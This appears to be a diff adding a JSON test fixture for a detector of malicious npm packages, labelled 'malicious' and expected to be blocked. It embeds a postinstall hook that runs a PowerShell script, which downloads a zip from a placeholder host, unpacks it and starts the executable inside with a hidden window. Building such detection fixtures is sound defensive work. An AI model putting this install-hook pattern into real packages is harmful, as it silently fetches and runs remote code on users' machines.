@@ -1,0 +1,18 @@
+{
+  "id": "powershell-setup-unpacks-and-starts",
+  "title": "Install script unpacks a download and starts what was in it",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The archive goes through Expand-Archive, so the program that starts has a name the download never says.",
+  "trigger": "npm install on Windows",
+  "incident": "leaderboardcoup: PowerShell stage that fetches, unpacks and starts",
+  "sources": [
+    "https://research.jfrog.com/post/leaderboardcoup-skills-sh-campaign-windows-infostealer/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-shell\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fixture\",\n  \"scripts\": {\n    \"postinstall\": \"powershell -File setup.ps1\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "setup.ps1": "# PAH-CANARY\n$zip = Join-Path $env:TEMP 'tool.zip'\n$dir = Join-Path $env:TEMP 'tool'\nStart-BitsTransfer -Source 'https://fixture-files.example/tool.zip' -Destination $zip\nExpand-Archive -LiteralPath $zip -DestinationPath $dir -Force\nStart-Process -FilePath (Join-Path $dir 'tool.exe') -WindowStyle Hidden\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
